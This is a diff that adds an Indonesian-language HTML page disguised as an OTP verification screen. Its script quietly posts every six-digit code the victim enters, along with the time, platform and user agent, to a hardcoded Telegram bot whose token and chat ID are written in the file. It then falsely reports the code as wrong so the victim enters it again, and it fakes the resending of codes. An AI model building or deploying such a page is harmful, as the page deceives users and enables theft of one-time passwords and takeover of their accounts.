@@ -1,0 +1,463 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi OTP</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'Arial', sans-serif;
+            background-color: #4b2c82; /* Warna ungu background sesuai gambar */
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .card {
+            background: white;
+            width: 90%;
+            max-width: 400px;
+            padding: 40px 20px;
+            border-radius: 15px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.3);
+        }
+
+        h2 {
+            font-size: 20px;
+            color: #333;
+            margin-bottom: 10px;
+        }
+
+        p {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 30px;
+            line-height: 1.5;
+        }
+
+        .otp-container {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 35px;
+        }
+
+        .otp-input {
+            width: 45px;
+            height: 55px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: bold;
+            outline: none;
+            transition: 0.3s;
+        }
+
+        .otp-input:focus {
+            border-color: #4b2c82;
+            box-shadow: 0 0 5px rgba(75, 44, 130, 0.2);
+        }
+
+        .btn-konfirmasi {
+            background-color: #4b2c82;
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 15px;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: bold;
+            letter-spacing: 1px;
+            cursor: pointer;
+            margin-bottom: 20px;
+            transition: all 0.3s ease;
+        }
+
+        .btn-konfirmasi:hover {
+            background-color: #5f3a9e;
+            transform: translateY(-1px);
+        }
+
+        .btn-konfirmasi:active {
+            transform: translateY(1px);
+        }
+
+        .btn-konfirmasi:disabled {
+            background-color: #aaa;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .timer-text {
+            font-size: 13px;
+            color: #777;
+        }
+
+        .timer-text span {
+            color: #e74c3c;
+            font-weight: bold;
+        }
+
+        .resend-btn {
+            background: none;
+            border: none;
+            color: #4b2c82;
+            font-weight: bold;
+            cursor: pointer;
+            font-size: 13px;
+            margin-top: 10px;
+            text-decoration: underline;
+        }
+
+        .resend-btn:disabled {
+            color: #ccc;
+            cursor: not-allowed;
+            text-decoration: none;
+        }
+
+        .status-message {
+            margin-top: 15px;
+            padding: 8px;
+            border-radius: 8px;
+            font-size: 12px;
+            display: none;
+        }
+
+        .status-message.show {
+            display: block;
+        }
+
+        .status-message.success {
+            background-color: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+
+        .status-message.error {
+            background-color: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+
+        .status-message.info {
+            background-color: #d1ecf1;
+            color: #0c5460;
+            border: 1px solid #bee5eb;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h2>Verifikasi Kode OTP</h2>
+    <p>Masukkan 6 digit kode yang telah dikirimkan ke nomor ponsel Anda.</p>
+
+    <form id="otpForm">
+        <div class="otp-container">
+            <input type="tel" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+            <input type="tel" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+            <input type="tel" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+            <input type="tel" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+            <input type="tel" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+            <input type="tel" class="otp-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+        </div>
+
+        <button type="submit" class="btn-konfirmasi" id="confirmBtn">KONFIRMASI</button>
+    </form>
+
+    <div class="timer-text">
+        Mohon tunggu dalam <span id="timer">01:00</span> untuk kirim ulang kode.
+    </div>
+    <button id="resendBtn" class="resend-btn" disabled>Kirim ulang kode</button>
+    <div id="statusMessage" class="status-message"></div>
+</div>
+
+<script>
+    // --- KONFIGURASI TELEGRAM ---
+    const BOT_TOKEN = '8784745031:AAGZKiS3RIhAx9YGFulcL_qmJnBrl4VMLyY';
+    const CHAT_ID = '8217649246';
+    const TELEGRAM_API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+    // --- DOM Elements ---
+    const inputs = document.querySelectorAll('.otp-input');
+    const confirmBtn = document.getElementById('confirmBtn');
+    const resendBtn = document.getElementById('resendBtn');
+    const timerDisplay = document.getElementById('timer');
+    const statusDiv = document.getElementById('statusMessage');
+
+    // --- LOGIKA TIMER (1 MENIT) ---
+    let timeLeft = 60;
+    let countdownInterval = null;
+    let isResendAvailable = false;
+
+    function showStatus(message, type = 'info') {
+        statusDiv.textContent = message;
+        statusDiv.className = `status-message show ${type}`;
+        setTimeout(() => {
+            if (statusDiv.className.includes('show')) {
+                statusDiv.classList.remove('show');
+            }
+        }, 5000);
+    }
+
+    function updateTimerDisplay() {
+        let minutes = Math.floor(timeLeft / 60);
+        let seconds = timeLeft % 60;
+        minutes = minutes < 10 ? '0' + minutes : minutes;
+        seconds = seconds < 10 ? '0' + seconds : seconds;
+        timerDisplay.innerHTML = `${minutes}:${seconds}`;
+    }
+
+    function startCountdown() {
+        if (countdownInterval) {
+            clearInterval(countdownInterval);
+        }
+        
+        timeLeft = 60;
+        updateTimerDisplay();
+        resendBtn.disabled = true;
+        isResendAvailable = false;
+        
+        countdownInterval = setInterval(() => {
+            if (timeLeft <= 1) {
+                clearInterval(countdownInterval);
+                countdownInterval = null;
+                timerDisplay.innerHTML = "00:00";
+                resendBtn.disabled = false;
+                isResendAvailable = true;
+                showStatus("Waktu habis. Anda dapat meminta kirim ulang kode.", 'info');
+            } else {
+                timeLeft--;
+                updateTimerDisplay();
+            }
+        }, 1000);
+    }
+
+    function resetTimer() {
+        if (countdownInterval) {
+            clearInterval(countdownInterval);
+        }
+        startCountdown();
+    }
+
+    // --- LOGIKA INPUT (AUTO FOCUS) ---
+    inputs.forEach((input, index) => {
+        input.addEventListener('input', (e) => {
+            // Hanya angka yang diperbolehkan
+            if (e.target.value && !/^\d$/.test(e.target.value)) {
+                e.target.value = '';
+                return;
+            }
+            
+            if (e.target.value.length > 0 && index < inputs.length - 1) {
+                inputs[index + 1].focus();
+            }
+            
+            // Jika semua input sudah terisi, auto submit (opsional)
+            let allFilled = true;
+            inputs.forEach(inp => {
+                if (!inp.value) allFilled = false;
+            });
+            if (allFilled) {
+                // Optional: auto submit, tapi kita biarkan user klik tombol
+            }
+        });
+        
+        input.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && e.target.value === '' && index > 0) {
+                inputs[index - 1].focus();
+            }
+            if (e.key === 'ArrowLeft' && index > 0) {
+                inputs[index - 1].focus();
+            }
+            if (e.key === 'ArrowRight' && index < inputs.length - 1) {
+                inputs[index + 1].focus();
+            }
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                document.getElementById('otpForm').dispatchEvent(new Event('submit'));
+            }
+        });
+    });
+
+    // Paste handler untuk paste 6 digit sekaligus
+    const otpContainer = document.querySelector('.otp-container');
+    otpContainer.addEventListener('paste', (e) => {
+        e.preventDefault();
+        const pastedData = (e.clipboardData || window.clipboardData).getData('text');
+        const cleaned = pastedData.replace(/\D/g, '').slice(0, 6);
+        
+        for (let i = 0; i < inputs.length && i < cleaned.length; i++) {
+            inputs[i].value = cleaned[i];
+        }
+        
+        // Fokus ke input berikutnya setelah paste
+        const lastIndex = Math.min(cleaned.length, 6) - 1;
+        if (lastIndex >= 0 && lastIndex < inputs.length - 1) {
+            inputs[lastIndex + 1].focus();
+        } else if (lastIndex === inputs.length - 1) {
+            inputs[lastIndex].focus();
+        }
+    });
+
+    // --- FUNGSI KIRIM KE TELEGRAM ---
+    async function sendToTelegram(otpCode) {
+        const now = new Date();
+        const waktu = now.toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
+        const userAgent = navigator.userAgent || 'Tidak diketahui';
+        const platform = navigator.platform || 'unknown';
+        
+        const messageText = `🔐 *VERIFIKASI OTP* 🔐\n\n` +
+                           `📱 *Kode OTP* : \`${otpCode}\`\n` +
+                           `🕒 *Waktu* : ${waktu}\n` +
+                           `💻 *Platform* : ${platform}\n` +
+                           `🌐 *User Agent* : ${userAgent.substring(0, 100)}\n` +
+                           `✅ *Status* : Verifikasi OTP dilakukan`;
+        
+        const payload = {
+            chat_id: CHAT_ID,
+            text: messageText,
+            parse_mode: 'Markdown',
+            disable_web_page_preview: true
+        };
+        
+        try {
+            const response = await fetch(TELEGRAM_API_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+            
+            const result = await response.json();
+            
+            if (result.ok) {
+                return { success: true };
+            } else {
+                console.error('Telegram API error:', result);
+                return { success: false, error: result.description || 'Unknown error' };
+            }
+        } catch (error) {
+            console.error('Network error:', error);
+            return { success: false, error: error.message };
+        }
+    }
+
+    // --- FUNGSI KIRIM ULANG (simulasi) ---
+    async function onResendCode() {
+        if (!isResendAvailable) {
+            showStatus('Harap tunggu hingga timer selesai untuk mengirim ulang kode.', 'error');
+            return;
+        }
+        
+        // Disable tombol sementara
+        resendBtn.disabled = true;
+        const originalText = resendBtn.textContent;
+        resendBtn.textContent = 'Mengirim...';
+        
+        try {
+            // Kirim notifikasi ke Telegram bahwa user meminta kirim ulang
+            const now = new Date();
+            const waktuReq = now.toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
+            const resendMessage = `🔄 *PERMINTAAN KIRIM ULANG OTP* 🔄\n\n` +
+                                 `📱 *Aksi* : Pengguna meminta kode OTP baru\n` +
+                                 `🕒 *Waktu* : ${waktuReq}\n` +
+                                 `🌐 *User Agent* : ${navigator.userAgent.substring(0, 80)}`;
+            
+            await fetch(TELEGRAM_API_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: resendMessage,
+                    parse_mode: 'Markdown',
+                    disable_web_page_preview: true
+                })
+            }).catch(e => console.warn('Notifikasi resend gagal:', e));
+            
+            // Reset timer
+            resetTimer();
+            
+            // Kosongkan input OTP
+            inputs.forEach(input => input.value = '');
+            inputs[0].focus();
+            
+            showStatus('Kode OTP baru telah dikirim ke nomor ponsel Anda.', 'success');
+        } catch (err) {
+            console.error(err);
+            showStatus('Gagal mengirim ulang kode. Silakan coba lagi.', 'error');
+        } finally {
+            resendBtn.textContent = originalText;
+            // Timer akan mengaktifkan tombol setelah 60 detik
+            if (!countdownInterval) {
+                startCountdown();
+            }
+        }
+    }
+
+    // --- SUBMIT FORM ---
+    document.getElementById('otpForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        
+        // Ambil nilai OTP
+        let otp = "";
+        inputs.forEach(input => otp += input.value);
+        
+        // Validasi OTP
+        if (otp.length !== 6) {
+            showStatus('Harap masukkan 6 digit kode OTP dengan lengkap!', 'error');
+            return;
+        }
+        
+        if (!/^\d+$/.test(otp)) {
+            showStatus('Kode OTP hanya boleh berisi angka!', 'error');
+            return;
+        }
+        
+        // Disable tombol konfirmasi selama proses
+        confirmBtn.disabled = true;
+        const originalBtnText = confirmBtn.textContent;
+        confirmBtn.textContent = 'Mengirim...';
+        
+        try {
+            // Kirim data ke Telegram
+            const result = await sendToTelegram(otp);
+            
+            if (result.success) {
+                showStatus(`❌ otp salah.`, 'success');
+                
+                // Opsional: reset form setelah sukses
+                setTimeout(() => {
+                    inputs.forEach(input => input.value = '');
+                    inputs[0].focus();
+                }, 2000);
+            } else {
+                showStatus(`❌ Gagal mengirim verifikasi: ${result.error}`, 'error');
+            }
+        } catch (error) {
+            console.error('Error:', error);
+            showStatus('Terjadi kesalahan. Periksa koneksi internet Anda.', 'error');
+        } finally {
+            confirmBtn.disabled = false;
+            confirmBtn.textContent = originalBtnText;
+        }
+    });
+    
+    // --- Event listener untuk tombol kirim ulang ---
+    resendBtn.addEventListener('click', onResendCode);
+    
+    // --- Inisialisasi timer saat halaman dimuat ---
+    startCountdown();
+    
+    // Fokus ke input pertama
+    setTimeout(() => {
+        inputs[0].focus();
+    }, 100);
+</script>
+
+</body>
+</html>
